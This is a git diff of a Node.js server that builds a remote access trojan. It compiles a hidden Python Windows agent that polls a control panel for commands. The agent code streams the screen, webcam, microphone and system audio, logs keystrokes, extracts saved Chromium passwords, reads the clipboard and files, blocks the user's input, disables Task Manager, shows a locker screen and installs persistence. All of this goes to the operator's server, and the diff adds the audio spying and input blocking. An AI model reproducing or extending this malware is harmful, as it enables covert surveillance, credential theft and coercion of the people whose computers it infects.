@@ -5,7 +5,7 @@ const os = require("os");
 const { execFile } = require("child_process");
 
 const app = express();
-app.use(express.json({ limit: "25mb" }));
+app.use(express.json({ limit: "35mb" }));
 app.use(express.static(path.join(__dirname, "public")));
 
 app.get("/", (req, res, next) => {
@@ -17,13 +17,11 @@ app.get("/", (req, res, next) => {
 });
 
 const STORE_FILE = path.join(__dirname, "account_devices.json");
+const BUILDS_DIR = path.join(__dirname, "builds");
 const ONLINE_TTL_MS = 10000;
 
-// accountKey ("login::password") -> Map(deviceId -> deviceObj)
 const accountDevices = new Map();
-// deviceId -> Array<{ action, payload }>
 const pendingCommands = new Map();
-// accountKey -> Array<{ id, targetId, channel, data }>
 const telemetryQueues = new Map();
 
 function makeAccountKey(login, password) {
@@ -103,10 +101,9 @@ function pushTelemetry(accKey, targetId, channel, data) {
     channel,
     data
   });
-  if (q.length > 400) q.splice(0, q.length - 400);
+  if (q.length > 600) q.splice(0, q.length - 600);
 }
 
-// Агент опрашивает сервер по HTTP (привязка по логину и паролю аккаунта)
 app.post("/api/agent/poll", (req, res) => {
   const { login, password, owner, deviceId, name, key, osName } = req.body || {};
   const accKey = makeAccountKey(login || owner, password || "");
@@ -132,7 +129,6 @@ app.post("/api/agent/poll", (req, res) => {
   res.json({ ok: true, commands: cmds });
 });
 
-// Агент отправляет телеметрию по HTTP
 app.post("/api/agent/telemetry", (req, res) => {
   const { login, password, owner, deviceId, channel, data } = req.body || {};
   const accKey = makeAccountKey(login || owner, password || "");
@@ -149,7 +145,6 @@ app.post("/api/agent/telemetry", (req, res) => {
   res.json({ ok: true });
 });
 
-// Агент сообщает об отключении — удаляем сразу
 app.post("/api/agent/offline", (req, res) => {
   const { login, password, owner, deviceId } = req.body || {};
   const accKey = makeAccountKey(login || owner, password || "");
@@ -163,7 +158,6 @@ app.post("/api/agent/offline", (req, res) => {
   res.json({ ok: true });
 });
 
-// Панель получает список онлайн-ПК по логину и паролю аккаунта
 app.get("/api/account/targets", (req, res) => {
   const accKey = makeAccountKey(req.query.login || req.query.owner, req.query.password || "");
   if (!accKey) return res.json({ targets: [] });
@@ -194,7 +188,6 @@ app.get("/api/account/targets", (req, res) => {
   res.json({ targets: list });
 });
 
-// Панель отправляет команду на ПК своего аккаунта
 app.post("/api/account/command", (req, res) => {
   const { login, password, owner, targetId, action, payload } = req.body || {};
   const accKey = makeAccountKey(login || owner, password || "");
@@ -219,7 +212,7 @@ app.post("/api/account/command", (req, res) => {
   }
 
   if (!m.has(targetId)) {
-    return res.status(404).json({ ok: false, error: "ПК не найден в аккаунте" });
+    return res.status(404).json({ ok: false, error: "ПК не найден в сессии" });
   }
 
   pushCommand(targetId, action, payload || {});
@@ -231,7 +224,6 @@ app.post("/api/account/command", (req, res) => {
   res.json({ ok: true });
 });
 
-// Панель забирает телеметрию по логину и паролю аккаунта
 app.get("/api/account/telemetry", (req, res) => {
   const accKey = makeAccountKey(req.query.login || req.query.owner, req.query.password || "");
   if (!accKey) return res.json({ items: [] });
@@ -241,33 +233,8 @@ app.get("/api/account/telemetry", (req, res) => {
   res.json({ items });
 });
 
-// Сборка .exe с зашитыми логином и паролем аккаунта (без IPv4 и без сокетов)
-app.post("/api/build-exe", (req, res) => {
-  const { buildKey, stealthMode, accountLogin, accountPassword, serverUrl } = req.body || {};
-  const cleanKey = String(buildKey || "").trim();
-  const ownerLogin = String(accountLogin || "admin").trim();
-  const ownerPass = String(accountPassword || "firdavs2014");
-
-  if (!cleanKey) {
-    return res.status(400).json({ ok: false, error: "Укажите ключ сборки" });
-  }
-  if (!ownerLogin || !ownerPass) {
-    return res.status(400).json({ ok: false, error: "Укажите логин и пароль аккаунта" });
-  }
-
-  const proto = req.headers["x-forwarded-proto"] === "https" || req.secure ? "https:" : "http:";
-  const defaultBase = `${proto}//${req.headers.host || "localhost:3000"}`;
-  const baseUrl = String(serverUrl || defaultBase).trim().replace(/\/+$/, "");
-
-  const safeName = cleanKey.replace(/[<>:"/\\|?*]/g, "_").trim() || "build";
-  const exeName = `${safeName}.exe`;
-  const workDir = fs.mkdtempSync(path.join(os.tmpdir(), "exe-build-"));
-  const pyFile = path.join(workDir, `src_${Date.now()}.py`);
-  const distDir = path.join(workDir, "dist");
-  const buildDir = path.join(workDir, "build");
-  const builtExe = path.join(distDir, `${path.basename(pyFile, ".py")}.exe`);
-
-  const agentCode = `import base64
+function buildAgentScript(ownerLogin, ownerPass, cleanKey, baseUrl) {
+  return `import base64
 import ctypes
 import hashlib
 import io
@@ -313,19 +280,36 @@ try:
 except Exception:
     cv2 = None
 
+try:
+    import sounddevice as sd
+    import numpy as np
+except Exception:
+    sd = None
+    np = None
+
 ACCOUNT_LOGIN = ${JSON.stringify(ownerLogin)}
 ACCOUNT_PASSWORD = ${JSON.stringify(ownerPass)}
 BUILD_KEY = ${JSON.stringify(cleanKey)}
 SERVER_BASE = ${JSON.stringify(baseUrl)}
 
-DEVICE_ID = "PC-" + hashlib.sha256(f"{ACCOUNT_LOGIN}:{BUILD_KEY}:{platform.node()}:{uuid.getnode()}".encode("utf-8")).hexdigest()[:10].upper()
+DEVICE_ID = "PC-" + hashlib.sha256(
+    f"{ACCOUNT_LOGIN}:{BUILD_KEY}:{platform.node()}:{uuid.getnode()}".encode("utf-8")
+).hexdigest()[:10].upper()
 
 STREAM_ACTIVE = False
 STREAM_STOP = threading.Event()
+STREAM_MONITOR = 1
+STREAM_QUALITY = 50
+STREAM_FPS = 6
+STREAM_ONE_SHOT = False
+
 CAM_ACTIVE = False
 CAM_STOP = threading.Event()
-CAM_WIN_OPEN = False
+AUDIO_PC_ACTIVE = False
+AUDIO_MIC_ACTIVE = False
+AUDIO_STOP = threading.Event()
 PC_CTRL_ENABLED = False
+BLOCK_LOCAL_INPUT = False
 KL_ENABLED = False
 KL_BUFFER = []
 KL_LOCK = threading.Lock()
@@ -370,6 +354,81 @@ def http_post_json(endpoint_path, payload, timeout=6):
     with urllib.request.urlopen(req, timeout=timeout) as resp:
         raw = resp.read().decode("utf-8", errors="replace")
         return json.loads(raw) if raw else {}
+
+
+def clamp_count(val):
+    try:
+        n = int(val)
+    except Exception:
+        n = 1
+    return max(1, min(100, n))
+
+
+def trigger_popup_alert(kind="error", title="Ошибка", text="", count=1):
+    rep = clamp_count(count)
+    kind_map = {"error": 0x10, "warning": 0x30, "info": 0x40}
+    flags = kind_map.get(str(kind or "error").lower(), 0x10) | 0x00040000
+    safe_title = str(title or "System")
+    safe_text = str(text or "")
+
+    def _worker():
+        for _ in range(rep):
+            try:
+                ctypes.windll.user32.MessageBoxW(0, safe_text, safe_title, flags)
+            except Exception:
+                pass
+            if rep > 1:
+                time.sleep(0.15)
+        send_telem("LOG", f"Показано окон ({kind}): {rep}")
+
+    threading.Thread(target=_worker, daemon=True).start()
+
+
+def speak_text_loop(text="", count=1):
+    rep = clamp_count(count)
+    raw = str(text or "").replace("'", "''")
+    if not raw.strip():
+        return
+
+    def _worker():
+        ps = (
+            "Add-Type -AssemblyName System.Speech; "
+            "$s = New-Object System.Speech.Synthesis.SpeechSynthesizer; "
+            f"for ($i = 0; $i -lt {rep}; $i++) {{ $s.Speak('{raw}') }}"
+        )
+        try:
+            run_ps(ps, timeout=max(20, rep * 8))
+            send_telem("LOG", f"Озвучка выполнена: {rep} раз(а)")
+        except Exception as e:
+            send_telem("LOG", f"Ошибка озвучки: {e}")
+
+    threading.Thread(target=_worker, daemon=True).start()
+
+
+def play_system_sound_loop(sound="error", count=1):
+    rep = clamp_count(count)
+    sound_map = {
+        "error": "Hand",
+        "question": "Question",
+        "warning": "Exclamation",
+        "info": "Asterisk",
+        "asterisk": "Asterisk",
+    }
+    sys_sound = sound_map.get(str(sound or "error").lower(), "Hand")
+
+    def _worker():
+        ps = (
+            f"for ($i = 0; $i -lt {rep}; $i++) {{ "
+            f"[System.Media.SystemSounds]::{sys_sound}.Play(); "
+            "Start-Sleep -Milliseconds 350 }"
+        )
+        try:
+            run_ps(ps, timeout=max(20, rep * 2 + 10))
+            send_telem("LOG", f"Звук ({sound}) воспроизведён: {rep} раз(а)")
+        except Exception as e:
+            send_telem("LOG", f"Ошибка звука: {e}")
+
+    threading.Thread(target=_worker, daemon=True).start()
 
 
 def send_telem(channel, data):
@@ -443,6 +502,24 @@ def click_mouse_norm(nx=None, ny=None, button="left"):
         pass
 
 
+def scroll_mouse_delta(delta_y):
+    try:
+        val = int(delta_y or 0)
+        if val != 0:
+            ctypes.windll.user32.mouse_event(0x0800, 0, 0, val, 0)
+    except Exception:
+        pass
+
+
+def set_local_input_blocked(blocked):
+    global BLOCK_LOCAL_INPUT
+    BLOCK_LOCAL_INPUT = bool(blocked)
+    try:
+        ctypes.windll.user32.BlockInput(1 if BLOCK_LOCAL_INPUT else 0)
+    except Exception:
+        pass
+
+
 VK_MAP = {
     "Enter": 0x0D,
     "Escape": 0x1B,
@@ -499,64 +576,88 @@ def type_text_payload(text):
         pass
 
 
+def capture_single_frame(sct, mon_idx, quality, channel="SCREEN_FRAME"):
+    idx = max(1, min(len(sct.monitors) - 1, int(mon_idx or 1))) if len(sct.monitors) > 1 else 0
+    mon = sct.monitors[idx]
+    shot = sct.grab(mon)
+    img = Image.frombytes("RGB", shot.size, shot.bgra, "raw", "BGRX")
+    img.thumbnail((1024, 576))
+    buf = io.BytesIO()
+    q = max(20, min(90, int(quality or 50)))
+    img.save(buf, format="JPEG", quality=q, optimize=True)
+    b64_jpg = base64.b64encode(buf.getvalue()).decode("ascii")
+    send_telem(channel, "data:image/jpeg;base64," + b64_jpg)
+
+
 def screen_stream_loop():
+    global STREAM_ONE_SHOT
     if not mss or not Image:
         return
     with mss.mss() as sct:
-        mon = sct.monitors[1] if len(sct.monitors) > 1 else sct.monitors[0]
         while not STREAM_STOP.is_set():
+            if STREAM_ONE_SHOT:
+                STREAM_ONE_SHOT = False
+                try:
+                    capture_single_frame(sct, STREAM_MONITOR, max(60, STREAM_QUALITY), "SNAPSHOT_FRAME")
+                except Exception:
+                    pass
             if not STREAM_ACTIVE:
-                time.sleep(0.25)
+                time.sleep(0.2)
                 continue
             try:
-                shot = sct.grab(mon)
-                img = Image.frombytes("RGB", shot.size, shot.bgra, "raw", "BGRX")
-                img.thumbnail((1024, 576))
-                buf = io.BytesIO()
-                img.save(buf, format="JPEG", quality=48, optimize=True)
-                b64_jpg = base64.b64encode(buf.getvalue()).decode("ascii")
-                send_telem("SCREEN_FRAME", "data:image/jpeg;base64," + b64_jpg)
+                capture_single_frame(sct, STREAM_MONITOR, STREAM_QUALITY, "SCREEN_FRAME")
             except Exception:
                 pass
-            time.sleep(0.25)
+            fps = max(1, min(15, int(STREAM_FPS or 6)))
+            time.sleep(1.0 / fps)
+
+
+def open_camera_device():
+    for idx in (0, 1, 2):
+        for backend in (getattr(cv2, "CAP_DSHOW", 0), 0):
+            try:
+                cap = cv2.VideoCapture(idx, backend) if backend else cv2.VideoCapture(idx)
+                if cap and cap.isOpened():
+                    ok, frame = cap.read()
+                    if ok and frame is not None:
+                        return cap
+                if cap:
+                    cap.release()
+            except Exception:
+                pass
+    return None
 
 
 def webcam_stream_loop():
-    global CAM_ACTIVE, CAM_WIN_OPEN
+    global CAM_ACTIVE
     cap = None
-    win_name = "Webcam"
+    fail_notified = False
     while not CAM_STOP.is_set():
         if not CAM_ACTIVE:
+            fail_notified = False
             if cap is not None:
                 try:
                     cap.release()
                 except Exception:
                     pass
                 cap = None
-            if CAM_WIN_OPEN and cv2 is not None:
-                try:
-                    cv2.destroyWindow(win_name)
-                except Exception:
-                    pass
-                CAM_WIN_OPEN = False
-            time.sleep(0.25)
+            time.sleep(0.2)
             continue
 
         if cv2 is None or Image is None:
-            send_telem("LOG", "Вебкамера недоступна: не установлен opencv-python (cv2) или Pillow.")
+            if not fail_notified:
+                send_telem("LOG", "Вебкамера: установите opencv-python и Pillow на ПК агента.")
+                fail_notified = True
             CAM_ACTIVE = False
             continue
 
         if cap is None:
-            cap = cv2.VideoCapture(0, cv2.CAP_DSHOW)
-            if not cap or not cap.isOpened():
-                if cap:
-                    cap.release()
-                cap = cv2.VideoCapture(0)
-            if not cap or not cap.isOpened():
-                send_telem("LOG", "Вебкамера на ПК не найдена или занята другим приложением.")
+            cap = open_camera_device()
+            if cap is None:
+                if not fail_notified:
+                    send_telem("LOG", "Вебкамера на ПК не найдена или занята другим приложением.")
+                    fail_notified = True
                 CAM_ACTIVE = False
-                cap = None
                 continue
 
         try:
@@ -564,29 +665,96 @@ def webcam_stream_loop():
             if not ok or frame is None:
                 time.sleep(0.15)
                 continue
-
-            small_preview = cv2.resize(frame, (320, 200))
-            cv2.imshow(win_name, small_preview)
-            CAM_WIN_OPEN = True
-            key_pressed = cv2.waitKey(1) & 0xFF
-            try:
-                vis = cv2.getWindowProperty(win_name, cv2.WND_PROP_VISIBLE)
-            except Exception:
-                vis = 1
-            if key_pressed == 27 or vis < 1:
-                CAM_ACTIVE = False
-                continue
-
             rgb = cv2.cvtColor(frame, cv2.COLOR_BGR2RGB)
             img = Image.fromarray(rgb)
             img.thumbnail((640, 480))
             buf = io.BytesIO()
-            img.save(buf, format="JPEG", quality=50, optimize=True)
+            img.save(buf, format="JPEG", quality=52, optimize=True)
             b64_jpg = base64.b64encode(buf.getvalue()).decode("ascii")
             send_telem("WEBCAM_FRAME", "data:image/jpeg;base64," + b64_jpg)
         except Exception:
             pass
-        time.sleep(0.12)
+        time.sleep(0.14)
+
+
+def find_loopback_device():
+    if sd is None:
+        return None
+    try:
+        devices = sd.query_devices()
+        hostapis = sd.query_hostapis()
+        wasapi_idx = None
+        for idx, ha in enumerate(hostapis):
+            if "WASAPI" in str(ha.get("name", "")).upper():
+                wasapi_idx = idx
+                break
+        for idx, dev in enumerate(devices):
+            name = str(dev.get("name", "")).lower()
+            is_loop = bool(dev.get("is_loopback")) or ("loopback" in name) or ("стерео микшер" in name) or ("stereo mix" in name)
+            if wasapi_idx is not None and dev.get("hostapi") == wasapi_idx and is_loop and dev.get("max_input_channels", 0) > 0:
+                return idx
+        for idx, dev in enumerate(devices):
+            name = str(dev.get("name", "")).lower()
+            if ("loopback" in name or "стерео микшер" in name or "stereo mix" in name) and dev.get("max_input_channels", 0) > 0:
+                return idx
+    except Exception:
+        pass
+    return None
+
+
+def audio_stream_loop():
+    global AUDIO_PC_ACTIVE, AUDIO_MIC_ACTIVE
+    sr = 16000
+    block_sec = 0.35
+    frames = int(sr * block_sec)
+    notified_missing = False
+    notified_loopback = False
+
+    while not AUDIO_STOP.is_set():
+        if not AUDIO_PC_ACTIVE and not AUDIO_MIC_ACTIVE:
+            notified_missing = False
+            notified_loopback = False
+            time.sleep(0.2)
+            continue
+
+        if sd is None or np is None:
+            if not notified_missing:
+                send_telem("LOG", "Звук/микрофон: установите sounddevice и numpy на ПК.")
+                notified_missing = True
+            AUDIO_PC_ACTIVE = False
+            AUDIO_MIC_ACTIVE = False
+            continue
+
+        try:
+            if AUDIO_MIC_ACTIVE:
+                mic_dev = sd.default.device[0] if isinstance(sd.default.device, (list, tuple)) else None
+                rec = sd.rec(frames, samplerate=sr, channels=1, dtype="int16", device=mic_dev)
+                sd.wait()
+                pcm_b64 = base64.b64encode(rec.tobytes()).decode("ascii")
+                send_telem("AUDIO_MIC", {"sr": sr, "pcm16": pcm_b64})
+
+            if AUDIO_PC_ACTIVE:
+                loop_dev = find_loopback_device()
+                if loop_dev is not None:
+                    dev_info = sd.query_devices(loop_dev)
+                    dev_sr = int(dev_info.get("default_samplerate") or sr)
+                    dev_ch = max(1, min(2, int(dev_info.get("max_input_channels") or 1)))
+                    rec_frames = int(dev_sr * block_sec)
+                    rec_pc = sd.rec(rec_frames, samplerate=dev_sr, channels=dev_ch, dtype="int16", device=loop_dev)
+                    sd.wait()
+                    mono = rec_pc.reshape(-1, dev_ch).mean(axis=1).astype("int16")
+                    pcm_pc_b64 = base64.b64encode(mono.tobytes()).decode("ascii")
+                    send_telem("AUDIO_PC", {"sr": dev_sr, "pcm16": pcm_pc_b64})
+                else:
+                    if not notified_loopback:
+                        send_telem("LOG", "Звук ПК: не найдено loopback-устройство / Стерео микшер в Windows.")
+                        notified_loopback = True
+                    AUDIO_PC_ACTIVE = False
+        except Exception as e:
+            if not notified_loopback:
+                send_telem("LOG", f"Ошибка захвата звука: {e}")
+                notified_loopback = True
+            time.sleep(0.25)
 
 
 def run_cmd_oem(args, timeout=20):
@@ -612,6 +780,58 @@ def run_ps(cmd, timeout=20):
     )
     raw = p.stdout or p.stderr or b""
     return raw.decode("cp866", errors="replace").strip()
+
+
+def get_sys_info():
+    cpu = platform.processor() or os.environ.get("PROCESSOR_IDENTIFIER", "CPU")
+    cores = os.cpu_count() or 1
+    ram_txt = ""
+    if psutil:
+        vm = psutil.virtual_memory()
+        ram_txt = f"RAM: {round(vm.used / (1024**3), 1)} / {round(vm.total / (1024**3), 1)} ГБ ({vm.percent}%)"
+    active_win = run_ps("""
+Add-Type -TypeDefinition 'using System; using System.Runtime.InteropServices; using System.Text; public class WinAct { [DllImport("user32.dll")] public static extern IntPtr GetForegroundWindow(); [DllImport("user32.dll")] public static extern int GetWindowText(IntPtr hWnd, StringBuilder text, int count); }'
+$h = [WinAct]::GetForegroundWindow()
+$sb = New-Object System.Text.StringBuilder 512
+[void][WinAct]::GetWindowText($h, $sb, 512)
+$sb.ToString()
+""")
+    ip_line = run_cmd_oem(["ipconfig"])
+    ipv4s = []
+    for line in ip_line.splitlines():
+        if "IPv4" in line or "IPv4 Address" in line:
+            ipv4s.append(line.strip())
+    return "\\n".join([
+        f"ПК: {platform.node()} ({os.environ.get('USERNAME', 'user')})",
+        f"ОС: {platform.system()} {platform.release()} ({platform.version()})",
+        f"CPU: {cpu} ({cores} потоков)",
+        ram_txt,
+        f"Активное окно: {active_win or '-'}",
+        "IPv4:",
+        *(ipv4s or ["не найдено"])
+    ])
+
+
+def get_clipboard_text():
+    out = run_ps("Get-Clipboard -Raw")
+    return out if out else "(буфер обмена пуст)"
+
+
+def set_clipboard_text(text):
+    safe = str(text or "").replace("'", "''")
+    run_ps(f"Set-Clipboard -Value '{safe}'")
+    send_telem("LOG", "Текст записан в буфер обмена ПК.")
+
+
+def power_action(mode):
+    if mode == "SHUTDOWN":
+        subprocess.run(["shutdown", "/s", "/t", "0"], creationflags=subprocess.CREATE_NO_WINDOW, check=False)
+    elif mode == "RESTART":
+        subprocess.run(["shutdown", "/r", "/t", "0"], creationflags=subprocess.CREATE_NO_WINDOW, check=False)
+    elif mode == "SLEEP":
+        run_ps("Add-Type -AssemblyName System.Windows.Forms; [System.Windows.Forms.Application]::SetSuspendState('Suspend', $false, $false)")
+    elif mode == "LOCK":
+        ctypes.windll.user32.LockWorkStation()
 
 
 def apply_taskmgr_registry(disabled):
@@ -996,6 +1216,49 @@ def list_fs_path(target_path=""):
     return {"path": norm, "parent": parent, "entries": entries[:300]}
 
 
+def upload_to_folder(folder_path="", file_name="", b64_content=""):
+    try:
+        if not b64_content or not file_name:
+            send_telem("LOG", "Загрузка файла: выберите файл и папку.")
+            return
+        safe_n = os.path.basename(file_name)
+        target_dir = os.path.abspath(folder_path or os.environ.get("TEMP", r"C:\\Temp"))
+        if not os.path.isdir(target_dir):
+            target_dir = os.path.dirname(target_dir)
+        os.makedirs(target_dir, exist_ok=True)
+        out_path = os.path.join(target_dir, safe_n)
+        with open(out_path, "wb") as f:
+            f.write(base64.b64decode(b64_content))
+        send_telem("LOG", f"Файл загружен на ПК: {out_path}")
+        send_telem("FS_LIST", list_fs_path(target_dir))
+    except Exception as e:
+        send_telem("LOG", f"Ошибка загрузки файла: {e}")
+
+
+def preview_text_file(entry_path):
+    try:
+        p = os.path.abspath(entry_path or "")
+        if not p or not os.path.isfile(p):
+            send_telem("TEXT_PREVIEW", {"path": p, "error": "Файл не найден"})
+            return
+        sz = os.path.getsize(p)
+        if sz > 512 * 1024:
+            send_telem("TEXT_PREVIEW", {"path": p, "error": "Файл слишком большой для предпросмотра (>512 КБ)"})
+            return
+        with open(p, "rb") as f:
+            raw = f.read()
+        for enc in ("utf-8", "cp1251", "cp866"):
+            try:
+                txt = raw.decode(enc)
+                send_telem("TEXT_PREVIEW", {"path": p, "text": txt})
+                return
+            except Exception:
+                continue
+        send_telem("TEXT_PREVIEW", {"path": p, "text": raw.decode("utf-8", errors="replace")})
+    except Exception as e:
+        send_telem("TEXT_PREVIEW", {"path": entry_path, "error": str(e)})
+
+
 def open_remote_file(file_path="", file_name="", b64_content=""):
     try:
         target = (file_path or "").strip()
@@ -1136,63 +1399,113 @@ if pynput_kb:
 
 
 def handle_exec(action, payload):
-    global KL_ENABLED, STREAM_ACTIVE, CAM_ACTIVE, TASKMGR_LOCKED, PC_CTRL_ENABLED
+    global KL_ENABLED, STREAM_ACTIVE, STREAM_MONITOR, STREAM_QUALITY, STREAM_FPS, STREAM_ONE_SHOT
+    global CAM_ACTIVE, AUDIO_PC_ACTIVE, AUDIO_MIC_ACTIVE, TASKMGR_LOCKED, PC_CTRL_ENABLED
+    p = payload or {}
+
     if action == "START_SCREEN":
         STREAM_ACTIVE = True
     elif action == "STOP_SCREEN":
         STREAM_ACTIVE = False
+    elif action == "POPUP_ALERT":
+        trigger_popup_alert(
+            p.get("kind", "error"),
+            p.get("title", "Ошибка"),
+            p.get("text", ""),
+            p.get("count", 1)
+        )
+    elif action == "SPEAK_TEXT":
+        speak_text_loop(p.get("text", ""), p.get("count", 1))
+    elif action == "PLAY_SOUND":
+        play_system_sound_loop(p.get("sound", "error"), p.get("count", 1))
+    elif action == "SCREEN_CFG":
+        if "monitor" in p:
+            STREAM_MONITOR = max(1, int(p.get("monitor") or 1))
+        if "quality" in p:
+            STREAM_QUALITY = max(20, min(90, int(p.get("quality") or 50)))
+        if "fps" in p:
+            STREAM_FPS = max(1, min(15, int(p.get("fps") or 6)))
+    elif action == "SNAPSHOT":
+        STREAM_ONE_SHOT = True
     elif action == "WEBCAM_ON":
         CAM_ACTIVE = True
     elif action == "WEBCAM_OFF":
         CAM_ACTIVE = False
+    elif action == "AUDIO_PC_ON":
+        AUDIO_PC_ACTIVE = True
+    elif action == "AUDIO_PC_OFF":
+        AUDIO_PC_ACTIVE = False
+    elif action == "AUDIO_MIC_ON":
+        AUDIO_MIC_ACTIVE = True
+    elif action == "AUDIO_MIC_OFF":
+        AUDIO_MIC_ACTIVE = False
     elif action == "PC_CTRL":
-        PC_CTRL_ENABLED = bool((payload or {}).get("enabled"))
+        PC_CTRL_ENABLED = bool(p.get("enabled"))
+        if not PC_CTRL_ENABLED:
+            set_local_input_blocked(False)
+    elif action == "BLOCK_INPUT":
+        set_local_input_blocked(bool(p.get("blocked")))
     elif action == "MOUSE_MOVE":
         if PC_CTRL_ENABLED:
-            move_mouse_norm((payload or {}).get("x", 0.5), (payload or {}).get("y", 0.5))
+            move_mouse_norm(p.get("x", 0.5), p.get("y", 0.5))
     elif action == "MOUSE_CLICK":
         if PC_CTRL_ENABLED:
-            click_mouse_norm((payload or {}).get("x"), (payload or {}).get("y"), (payload or {}).get("button", "left"))
+            click_mouse_norm(p.get("x"), p.get("y"), p.get("button", "left"))
     elif action == "MOUSE_RIGHT":
         if PC_CTRL_ENABLED:
-            click_mouse_norm((payload or {}).get("x"), (payload or {}).get("y"), "right")
+            click_mouse_norm(p.get("x"), p.get("y"), "right")
+    elif action == "MOUSE_SCROLL":
+        if PC_CTRL_ENABLED:
+            scroll_mouse_delta(p.get("deltaY", 0))
     elif action == "KEY_PRESS":
         if PC_CTRL_ENABLED:
-            press_key_payload(payload or {})
+            press_key_payload(p)
     elif action == "TYPE_TEXT":
         if PC_CTRL_ENABLED:
-            type_text_payload((payload or {}).get("text", ""))
+            type_text_payload(p.get("text", ""))
+    elif action == "SYS_INFO":
+        send_telem("SYS_INFO", get_sys_info())
+    elif action == "CLIP_GET":
+        send_telem("CLIP_TEXT", get_clipboard_text())
+    elif action == "CLIP_SET":
+        set_clipboard_text(p.get("text", ""))
+    elif action == "POWER_CMD":
+        power_action(str(p.get("mode") or ""))
     elif action == "DISABLE_TASKMGR":
-        TASKMGR_LOCKED = bool(payload.get("disabled", True))
+        TASKMGR_LOCKED = bool(p.get("disabled", True))
         set_taskmgr_disabled(TASKMGR_LOCKED)
     elif action in ("TOP_PROCS", "ALL_PROCS", "NET_PROCS"):
         send_telem("PROCESSES", get_processes(action))
     elif action == "KILL_PROC":
-        kill_process(payload.get("pid"), payload.get("name", ""))
+        kill_process(p.get("pid"), p.get("name", ""))
     elif action == "IPCONFIG":
         send_telem("IPCONFIG", run_cmd_oem(["ipconfig", "/all"]))
     elif action == "ROTATE":
-        rotate_screen(payload.get("deg", 0))
+        rotate_screen(p.get("deg", 0))
     elif action == "INVERT_SCREEN":
-        invert_screen(payload.get("sec", 5))
+        invert_screen(p.get("sec", 5))
     elif action == "SHAKE":
-        shake_screen(payload.get("sec", 5))
+        shake_screen(p.get("sec", 5))
     elif action == "MONITOR_OFF":
-        set_monitor_power(bool(payload.get("off", True)))
+        set_monitor_power(bool(p.get("off", True)))
     elif action == "LOCKER_ON":
-        open_locker(payload.get("text", "Заблокировано"), payload.get("password", ""))
+        open_locker(p.get("text", "Заблокировано"), p.get("password", ""))
     elif action == "LOCKER_OFF":
         close_locker(unlock_taskmgr=True)
     elif action == "IMMORTAL":
-        set_persistence(bool(payload.get("enabled")))
+        set_persistence(bool(p.get("enabled")))
     elif action == "OPEN_FILE":
-        open_remote_file(payload.get("path", ""), payload.get("name", ""), payload.get("b64", ""))
+        open_remote_file(p.get("path", ""), p.get("name", ""), p.get("b64", ""))
+    elif action == "FS_UPLOAD":
+        upload_to_folder(p.get("dir", ""), p.get("name", ""), p.get("b64", ""))
+    elif action == "FS_PREVIEW":
+        preview_text_file(p.get("path", ""))
     elif action == "FS_LIST":
-        send_telem("FS_LIST", list_fs_path(payload.get("path", "")))
+        send_telem("FS_LIST", list_fs_path(p.get("path", "")))
     elif action == "FS_DOWNLOAD":
-        download_remote_entry(payload.get("path", ""))
+        download_remote_entry(p.get("path", ""))
     elif action == "FS_DELETE":
-        delete_remote_entry(payload.get("path", ""), payload.get("currentDir", ""))
+        delete_remote_entry(p.get("path", ""), p.get("currentDir", ""))
     elif action == "KL_ON":
         KL_ENABLED = True
     elif action == "KL_OFF":
@@ -1204,10 +1517,14 @@ def handle_exec(action, payload):
     elif action == "GET_PASS":
         send_telem("PASSWORDS", extract_chromium_passwords())
     elif action == "KILL_RAT":
+        set_local_input_blocked(False)
         STREAM_ACTIVE = False
         CAM_ACTIVE = False
+        AUDIO_PC_ACTIVE = False
+        AUDIO_MIC_ACTIVE = False
         STREAM_STOP.set()
         CAM_STOP.set()
+        AUDIO_STOP.set()
         TASKMGR_LOCKED = False
         set_taskmgr_disabled(False)
         set_persistence(False)
@@ -1247,47 +1564,135 @@ def poll_loop():
 hide_console_window()
 threading.Thread(target=screen_stream_loop, daemon=True).start()
 threading.Thread(target=webcam_stream_loop, daemon=True).start()
+threading.Thread(target=audio_stream_loop, daemon=True).start()
 threading.Thread(target=guardian_loop, daemon=True).start()
 threading.Thread(target=taskmgr_guard_loop, daemon=True).start()
 poll_loop()
 `;
+}
 
-  fs.writeFileSync(pyFile, agentCode, "utf8");
-
-  const args = [
-    "--onefile",
-    ...(stealthMode !== false ? ["--noconsole"] : []),
-    "--distpath", distDir,
-    "--workpath", buildDir,
-    "--specpath", workDir,
-    pyFile
-  ];
-
-  const pyArgs = ["-m", "PyInstaller", ...args];
-
-  execFile("python", pyArgs, { timeout: 120000 }, (err, stdout, stderr) => {
-    if (err || !fs.existsSync(builtExe)) {
-      execFile("py", ["-3", ...pyArgs], { timeout: 120000 }, (err2, stdout2, stderr2) => {
-        if (err2 || !fs.existsSync(builtExe)) {
-          fs.rmSync(workDir, { recursive: true, force: true });
-          return res.status(500).json({
-            ok: false,
-            error: "Не удалось собрать .exe на сервере. Проверьте установку Python и PyInstaller.",
-            details: (stderr2 || stderr || err2?.message || err?.message || "").slice(-400)
-          });
+function runPyInstallerBuild(pyInstallerArgs, cwdDir) {
+  return new Promise((resolve) => {
+    const opts = { timeout: 240000, cwd: cwdDir, maxBuffer: 20 * 1024 * 1024 };
+    execFile("python", pyInstallerArgs, opts, (err, stdout, stderr) => {
+      if (!err) {
+        return resolve({ ok: true, stdout, stderr });
+      }
+      execFile("py", ["-3", ...pyInstallerArgs], opts, (err2, stdout2, stderr2) => {
+        if (!err2) {
+          return resolve({ ok: true, stdout: stdout2, stderr: stderr2 });
         }
-
-        res.download(builtExe, exeName, () => {
-          fs.rmSync(workDir, { recursive: true, force: true });
-        });
+        const details = [
+          err && err.message,
+          stderr && stderr.toString().trim(),
+          err2 && err2.message,
+          stderr2 && stderr2.toString().trim()
+        ].filter(Boolean).join(" | ");
+        resolve({ ok: false, error: details || "Ошибка запуска PyInstaller" });
       });
-      return;
-    }
-
-    res.download(builtExe, exeName, () => {
-      fs.rmSync(workDir, { recursive: true, force: true });
     });
   });
+}
+
+app.post("/api/build-exe", async (req, res) => {
+  const { buildKey, stealthMode, accountLogin, accountPassword, serverUrl, downloadScriptOnly } = req.body || {};
+  const cleanKey = String(buildKey || "").trim();
+  const ownerLogin = String(accountLogin || "admin").trim();
+  const ownerPass = String(accountPassword || "firdavs2014");
+
+  if (!cleanKey) {
+    return res.status(400).json({ ok: false, error: "Укажите ключ сборки" });
+  }
+  if (!ownerLogin || !ownerPass) {
+    return res.status(400).json({ ok: false, error: "Укажите логин и пароль аккаунта" });
+  }
+
+  const proto = req.headers["x-forwarded-proto"] === "https" || req.secure ? "https:" : "http:";
+  const defaultBase = `${proto}//${req.headers.host || "localhost:3000"}`;
